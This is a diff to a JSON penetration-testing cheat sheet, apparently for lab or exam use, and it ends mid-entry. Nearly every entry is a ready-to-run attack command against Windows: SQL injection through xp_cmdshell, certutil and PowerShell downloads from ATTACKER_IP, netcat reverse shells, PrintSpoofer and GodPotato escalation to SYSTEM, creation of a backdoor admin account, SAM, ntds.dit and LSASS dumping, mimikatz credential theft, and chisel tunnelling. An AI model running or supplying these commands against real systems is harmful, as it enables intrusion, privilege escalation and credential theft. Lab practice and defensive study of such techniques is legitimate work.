@@ -5443,11 +5443,11 @@
     "explanation": "1a. Manual enable, for a client without the helper (sqsh, a web SQLi, a GUI). Then EXEC xp_cmdshell 'whoami'"
    },
    {
-    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -o C:\\Windows\\Temp\\nc.exe\"';",
+    "cmd": "EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -o %TEMP%\\nc.exe\"';",
     "explanation": "1b. Pull nc.exe from your ~/evil server (cd ~/evil && python3 -m http.server 8081). Listener up first: sudo rlwrap nc -lvnp 443"
    },
    {
-    "cmd": "EXEC xp_cmdshell 'C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe';",
+    "cmd": "EXEC xp_cmdshell '%TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe';",
     "explanation": "1c. The shell, as the SQL service account. Now whoami /priv and the Windows privesc tab"
    },
    {
@@ -8501,7 +8501,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "'; EXEC xp_cmdshell 'powershell -c \"iwr http://ATTACKER_IP:8081/shell.exe -OutFile C:\\Windows\\Temp\\s.exe\"';-- -",
+    "cmd": "'; EXEC xp_cmdshell 'powershell -c iwr http://ATTACKER_IP:8081/shell.exe -OutFile %TEMP%\\s.exe';-- -",
     "explanation": "Download reverse shell via xp_cmdshell",
     "note": "Download-and-run, once xp_cmdshell works. Set up your listener first and remember the target writes to C:\\\\Windows\\\\Temp, which you may need to clean up for the report."
    },
@@ -16154,97 +16154,73 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe %TEMP%\\ps.exe\"",
     "explanation": "The potato",
     "section": "DOWNLOAD",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile %TEMP%\\ps.exe\"",
     "explanation": "Same file with iwr",
     "section": "DOWNLOAD",
-    "route": "evil-winrm",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe %TEMP%\\nc.exe\"",
     "explanation": "nc.exe, the payload the potato runs - no msfvenom, no rev.exe to build",
     "section": "DOWNLOAD",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/nc.exe -OutFile %TEMP%\\nc.exe\"",
     "explanation": "Same file with iwr",
     "section": "DOWNLOAD",
-    "route": "evil-winrm",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe %TEMP%\\gp.exe\"",
     "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has",
     "section": "DOWNLOAD",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile C:\\Windows\\Temp\\gp.exe",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile %TEMP%\\gp.exe\"",
     "explanation": "Same file with iwr",
     "section": "DOWNLOAD",
-    "route": "evil-winrm",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ],
     "fallback": true,
     "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
-    "explanation": "The potato",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe\"",
-    "explanation": "Same file with iwr",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)",
-    "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/nc.exe C:\\Windows\\Temp\\nc.exe",
-    "explanation": "nc.exe, the payload the potato runs - no msfvenom, no rev.exe to build",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/nc.exe -OutFile C:\\Windows\\Temp\\nc.exe\"",
-    "explanation": "Same file with iwr",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)",
-    "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
-   },
-   {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
-    "explanation": "GodPotato, Server 2022 / Win11 / anything where PrintSpoofer says the spooler is off or fails. Needs .NET 4 - which every modern build has",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)"
-   },
-   {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile C:\\Windows\\Temp\\gp.exe\"",
-    "explanation": "Same file with iwr",
-    "section": "DOWNLOAD",
-    "route": "Rev shell (cmd)",
-    "fallback": true,
-    "useWhen": "Defender deleted it / certutil blocked → iwr download, try GodPotato."
-   },
-   {
-    "cmd": "copy \\\\tsclient\\evil\\PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\PrintSpoofer64.exe %TEMP%\\ps.exe\"",
     "explanation": "The potato, from the shared drive",
     "section": "DOWNLOAD",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe C:\\Windows\\Temp\\ps.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/PrintSpoofer64.exe %TEMP%\\ps.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "DOWNLOAD",
     "route": "RDP",
@@ -16252,20 +16228,20 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile C:\\Windows\\Temp\\ps.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/PrintSpoofer64.exe -OutFile %TEMP%\\ps.exe\"",
     "explanation": "The PowerShell form",
     "section": "DOWNLOAD",
     "route": "RDP",
     "fallback": true
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\GodPotato-NET4.exe %TEMP%\\gp.exe\"",
     "explanation": "GodPotato too, in case the spooler is off",
     "section": "DOWNLOAD",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe C:\\Windows\\Temp\\gp.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/GodPotato-NET4.exe %TEMP%\\gp.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "DOWNLOAD",
     "route": "RDP",
@@ -16273,14 +16249,14 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile C:\\Windows\\Temp\\gp.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/GodPotato-NET4.exe -OutFile %TEMP%\\gp.exe\"",
     "explanation": "The PowerShell form",
     "section": "DOWNLOAD",
     "route": "RDP",
     "fallback": true
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\nc.exe C:\\Windows\\Temp\\nc.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\nc.exe %TEMP%\\nc.exe\"",
     "explanation": "nc.exe, only if you want a callback shell as well",
     "section": "DOWNLOAD",
     "route": "RDP",
@@ -16288,59 +16264,65 @@
     "useWhen": "you want the SYSTEM shell in a separate listener"
    },
    {
-    "cmd": "cmd /c \"for %f in (nc.exe ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
-    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"for %f in (nc.exe ps.exe gp.exe) do @if exist %TEMP%\\%f (echo OK %f) else (echo MISSING %f)\"",
+    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "RUN",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "cmd": "cmd /c \"echo %TEMP%\\nc.exe ATTACKER_IP 443 -e cmd.exe > %TEMP%\\r.bat\"",
+    "explanation": "PrintSpoofer and GodPotato take ONE argument. Writing the command into a .bat keeps quotes out of the line, so it pastes the same in evil-winrm, a cmd shell and RDP. %TEMP% is expanded now, so the .bat holds your real Temp path - SYSTEM can read it",
+    "section": "RUN",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\ps.exe -c %TEMP%\\r.bat\"",
     "explanation": "PrintSpoofer (spooler RUNNING): runs nc.exe as SYSTEM and your listener gets the shell. Use -c with a callback - -i hangs over WinRM and a reverse shell",
     "section": "RUN",
-    "route": "evil-winrm"
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ]
    },
    {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
+    "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\r.bat\"",
     "explanation": "GodPotato: Server 2022 / Win11, or anywhere the spooler is off",
     "section": "RUN",
-    "route": "evil-winrm",
+    "route": [
+     "evil-winrm",
+     "Rev shell (cmd)"
+    ],
     "fallback": true,
     "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
    },
    {
-    "cmd": "cmd /c \"for %f in (nc.exe ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
-    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
-    "section": "RUN",
-    "route": "Rev shell (cmd)"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -c \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "PrintSpoofer (spooler RUNNING): runs nc.exe as SYSTEM and your listener gets the shell. Use -c with a callback - -i hangs over WinRM and a reverse shell",
-    "section": "RUN",
-    "route": "Rev shell (cmd)"
-   },
-   {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"C:\\Windows\\Temp\\nc.exe ATTACKER_IP 443 -e cmd.exe\"",
-    "explanation": "GodPotato: Server 2022 / Win11, or anywhere the spooler is off",
-    "section": "RUN",
-    "route": "Rev shell (cmd)",
-    "fallback": true,
-    "useWhen": "sc.exe query spooler says not running or access denied, or PrintSpoofer fails"
-   },
-   {
-    "cmd": "cmd /c \"for %f in (ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)\"",
-    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"for %f in (ps.exe gp.exe) do @if exist %TEMP%\\%f (echo OK %f) else (echo MISSING %f)\"",
+    "explanation": "One line per file, OK or MISSING. MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "RUN",
     "route": "RDP"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\ps.exe -i -c cmd",
+    "cmd": "cmd /c \"%TEMP%\\ps.exe -i -c cmd\"",
     "explanation": "SYSTEM cmd in the same RDP window - no listener needed",
     "section": "RUN",
     "route": "RDP"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "cmd": "cmd /c \"echo net user hacker Passw0rd! /add > %TEMP%\\a.bat & echo net localgroup administrators hacker /add >> %TEMP%\\a.bat\"",
+    "explanation": "Two lines into a.bat - add a local admin you can RDP / WinRM in as",
+    "section": "RUN",
+    "route": "RDP",
+    "fallback": true,
+    "useWhen": "the spooler is off, so PrintSpoofer cannot run"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\a.bat\"",
     "explanation": "GodPotato cannot hand you an interactive window: add a local admin as SYSTEM, then RDP back in as it",
     "section": "RUN",
     "route": "RDP",
@@ -16348,17 +16330,29 @@
     "useWhen": "the spooler is off, so PrintSpoofer cannot run"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c whoami > C:\\Windows\\Temp\\sys.txt\"",
+    "cmd": "cmd /c \"echo whoami ^> %TEMP%\\sys.txt > %TEMP%\\w.bat\"",
+    "explanation": "whoami as SYSTEM, written into YOUR Temp so you can read it back (^> keeps the > inside the .bat)",
+    "section": "NO SHELL BACK"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\w.bat\"",
     "explanation": "Proof that the potato works before the shell: nt authority\\system in the file means the only remaining problem is the callback (egress, AV eating nc.exe)",
     "section": "NO SHELL BACK"
    },
    {
-    "cmd": "type C:\\Windows\\Temp\\sys.txt",
+    "cmd": "cmd /c \"type %TEMP%\\sys.txt\"",
     "explanation": "nt authority\\system in it: the potato works, the callback is the problem (egress, AV eating nc.exe)",
     "section": "NO SHELL BACK"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\gp.exe -cmd \"cmd /c net user hacker Passw0rd! /add && net localgroup administrators hacker /add\"",
+    "cmd": "cmd /c \"echo net user hacker Passw0rd! /add > %TEMP%\\a.bat & echo net localgroup administrators hacker /add >> %TEMP%\\a.bat\"",
+    "explanation": "Two lines into a.bat - add a local admin you can RDP / WinRM in as",
+    "section": "NO SHELL BACK",
+    "fallback": true,
+    "useWhen": "no callback is possible at all"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\gp.exe -cmd %TEMP%\\a.bat\"",
     "explanation": "No callback possible at all: add a local admin as SYSTEM and come back in over RDP / WinRM / psexec with it",
     "section": "NO SHELL BACK",
     "fallback": true,
@@ -16383,7 +16377,7 @@
     "explanation": "Confirm you actually hold SeBackupPrivilege"
    },
    {
-    "cmd": "cmd /c \"reg save HKLM\\SAM C:\\Windows\\Temp\\sam.bak && reg save HKLM\\SYSTEM C:\\Windows\\Temp\\sys.bak\"",
+    "cmd": "cmd /c \"reg save HKLM\\SAM %TEMP%\\sam.bak && reg save HKLM\\SYSTEM %TEMP%\\sys.bak\"",
     "explanation": "Save the SAM and SYSTEM hives to disk using that privilege. Wrapped in cmd /c so the & chain also runs from a PowerShell / evil-winrm prompt"
    },
    {
@@ -16452,11 +16446,11 @@
   ],
   "alternatives": [
    {
-    "cmd": "robocopy /B C:\\Windows\\NTDS C:\\Windows\\Temp ntds.dit",
+    "cmd": "cmd /c \"robocopy /B C:\\Windows\\NTDS %TEMP% ntds.dit\"",
     "explanation": "Copy ntds.dit with the backup flag - the full AD database, relevant on a DC"
    },
    {
-    "cmd": "diskshadow /s C:\\Windows\\Temp\\shadow.txt",
+    "cmd": "cmd /c \"diskshadow /s %TEMP%\\shadow.txt\"",
     "explanation": "diskshadow route: create a VSS copy to reach ntds.dit when a direct copy is locked"
    },
    {
@@ -16481,7 +16475,7 @@
     "explanation": "Confirm you hold SeDebugPrivilege"
    },
    {
-    "cmd": "procdump.exe -accepteula -ma lsass.exe C:\\Windows\\Temp\\lsass.dmp",
+    "cmd": "cmd /c \"procdump.exe -accepteula -ma lsass.exe %TEMP%\\lsass.dmp\"",
     "explanation": "Dump LSASS memory with procdump"
    },
    {
@@ -16549,7 +16543,7 @@
   ],
   "alternatives": [
    {
-    "cmd": "rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id C:\\Windows\\Temp\\lsass.dmp full",
+    "cmd": "cmd /c \"powershell -c rundll32.exe C:\\Windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).Id %TEMP%\\lsass.dmp full\"",
     "explanation": "Dump LSASS with the built-in comsvcs.dll MiniDump - no external tool to drop",
     "note": "Often evades simpler AV than procdump; still blocked by LSASS protection."
    },
@@ -17566,13 +17560,13 @@
   ],
   "alternatives": [
    {
-    "cmd": "copy \\\\tsclient\\evil\\chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\chisel.exe %TEMP%\\chisel.exe\"",
     "explanation": "On the box: chisel from the shared drive",
     "section": "TRANSFER",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe %TEMP%\\chisel.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "TRANSFER",
     "route": "RDP",
@@ -17580,14 +17574,14 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/chisel.exe -OutFile %TEMP%\\chisel.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": "RDP",
     "fallback": true
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe C:\\Windows\\Temp\\chisel.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/chisel.exe %TEMP%\\chisel.exe\"",
     "explanation": "chisel from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
     "route": [
@@ -17597,39 +17591,31 @@
    },
    {
     "section": "TRANSFER",
-    "cmd": "curl http://ATTACKER_IP:8081/chisel.exe -o C:\\Windows\\Temp\\chisel.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/chisel.exe -o %TEMP%\\chisel.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ]
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/chisel.exe -OutFile %TEMP%\\chisel.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "section": "TRANSFER",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://ATTACKER_IP:8081/chisel.exe -OutFile C:\\Windows\\Temp\\chisel.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ]
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\chisel.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\chisel.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888",
+    "cmd": "cmd /c \"%TEMP%\\chisel.exe client ATTACKER_IP:8000 R:8888:127.0.0.1:8888\"",
     "explanation": "Reverse-forward the internal port back to your Kali box",
     "section": "FORWARD"
    },
@@ -17795,7 +17781,7 @@
     ]
    },
    {
-    "cmd": "sc.exe config <ServiceName> binpath= \"C:\\Windows\\Temp\\rev.exe\"",
+    "cmd": "cmd /c \"sc.exe config <ServiceName> binpath= %TEMP%\\rev.exe\"",
     "explanation": "If the service CONFIG is writable, repoint its binpath at your payload",
     "note": "Overwrites the service binary path - note the original to restore it."
    },
@@ -18117,8 +18103,8 @@
     "explanation": "Check whether the autorun binary is writable by your user"
    },
    {
-    "cmd": "copy C:\\Windows\\Temp\\rev.exe \"C:\\path\\to\\autorun\\binary.exe\"",
-    "explanation": "Replace the autorun binary with your reverse shell - it fires at the next login"
+    "cmd": "cmd /c \"copy /y %TEMP%\\rev.exe C:\\path\\to\\autorun\\binary.exe\"",
+    "explanation": "A target path with spaces: use its 8.3 short name from dir /x (quotes inside cmd /c break in evil-winrm)"
    }
   ],
   "links": [
@@ -18465,13 +18451,13 @@
     "useWhen": "Remmina is not set up"
    },
    {
-    "cmd": "copy \\\\tsclient\\evil\\exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "cmd /c \"copy \\\\tsclient\\evil\\exploit.exe %TEMP%\\exploit.exe\"",
     "explanation": "On the box: the exploit from the shared drive",
     "section": "TRANSFER",
     "route": "RDP"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe %TEMP%\\exploit.exe\"",
     "explanation": "Pull it over HTTP instead (python3 -m http.server 8081 in ~/evil)",
     "section": "TRANSFER",
     "route": "RDP",
@@ -18479,14 +18465,14 @@
     "useWhen": "\\\\tsclient is empty or drive redirection is blocked - dir \\\\tsclient shows the share name if it isn't evil"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/exploit.exe -OutFile %TEMP%\\exploit.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": "RDP",
     "fallback": true
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/exploit.exe %TEMP%\\exploit.exe\"",
     "explanation": "The chosen exploit from ~/evil (python3 -m http.server 8081 on Kali)",
     "section": "TRANSFER",
     "route": [
@@ -18496,39 +18482,31 @@
    },
    {
     "section": "TRANSFER",
-    "cmd": "curl http://ATTACKER_IP:8081/exploit.exe -o C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/exploit.exe -o %TEMP%\\exploit.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ]
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/exploit.exe -OutFile %TEMP%\\exploit.exe\"",
     "explanation": "The PowerShell form",
     "section": "TRANSFER",
     "route": [
-     "cmd (rev shell)"
+     "cmd (rev shell)",
+     "PowerShell (evil-winrm)"
     ],
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "section": "TRANSFER",
-    "fallback": true,
-    "useWhen": "certutil is blocked or Defender deleted the file",
-    "cmd": "iwr http://ATTACKER_IP:8081/exploit.exe -OutFile C:\\Windows\\Temp\\exploit.exe",
-    "explanation": "evil-winrm is PowerShell: iwr natively (curl there is an alias for Invoke-WebRequest, not curl.exe)",
-    "route": [
-     "PowerShell (evil-winrm)"
-    ]
-   },
-   {
-    "cmd": "cmd /c \"if exist C:\\Windows\\Temp\\exploit.exe (echo OK) else (echo MISSING)\"",
-    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on C:\\Windows\\Temp can say File Not Found for a file that is there.",
+    "cmd": "cmd /c \"if exist %TEMP%\\exploit.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
     "section": "TRANSFER"
    },
    {
-    "cmd": "C:\\Windows\\Temp\\exploit.exe",
+    "cmd": "cmd /c \"%TEMP%\\exploit.exe\"",
     "explanation": "Run it",
     "section": "RUN",
     "note": "A kernel exploit can blue-screen the box; use a tested build and expect you may need a revert."
@@ -18713,57 +18691,54 @@
     "env": "kali"
    },
    {
-    "cmd": "certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"certutil -urlcache -f http://ATTACKER_IP:8081/mimikatz.exe %TEMP%\\mk.exe\"",
     "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
     "section": "DUMP",
-    "route": "A shell on the box",
-    "shell": "cmd"
+    "route": "A shell on the box"
    },
    {
-    "cmd": "curl http://ATTACKER_IP:8081/mimikatz.exe -o C:\\Windows\\Temp\\mk.exe",
+    "cmd": "cmd /c \"curl http://ATTACKER_IP:8081/mimikatz.exe -o %TEMP%\\mk.exe\"",
     "explanation": "curl.exe ships with Windows 10+. -o, not -OutFile: in cmd, curl is the real curl and -OutFile is read as a user name (it prompts for a password)",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "fallback": true,
     "useWhen": "certutil is blocked or Defender deleted the file"
    },
    {
-    "cmd": "powershell -c \"iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe\"",
+    "cmd": "cmd /c \"powershell -c iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile %TEMP%\\mk.exe\"",
     "explanation": "iwr from cmd needs powershell -c in front - plain iwr / wget are 'not recognized' in cmd",
     "section": "DUMP",
     "route": "A shell on the box",
-    "shell": "cmd",
     "fallback": true
    },
    {
-    "cmd": "iwr http://ATTACKER_IP:8081/mimikatz.exe -OutFile C:\\Windows\\Temp\\mk.exe",
-    "explanation": "Pull mimikatz from ~/evil on Kali (python3 -m http.server 8081 there)",
+    "cmd": "cmd /c \"if exist %TEMP%\\mk.exe (echo OK) else (echo MISSING)\"",
+    "explanation": "MISSING = the download failed or Defender ate it. if exist, not dir: as a low-priv user, dir on %TEMP% can say File Not Found for a file that is there.",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "cmd": "cmd /c \"%TEMP%\\mk.exe privilege::debug sekurlsa::logonpasswords lsadump::sam lsadump::secrets exit > %TEMP%\\mk.txt\"",
+    "explanation": "LSASS logons (cleartext, NT hashes of everyone logged on), the local SAM and LSA secrets (service-account passwords) in one run. Needs an elevated or SYSTEM shell · \"log\" writes everything to mk.txt so you can take the file instead of a screenshot Output goes to mk.txt (a \"log <path>\" argument would need quotes, which break in evil-winrm).",
+    "section": "DUMP",
+    "route": "A shell on the box"
+   },
+   {
+    "section": "DUMP",
+    "route": "A shell on the box",
+    "shell": "ps",
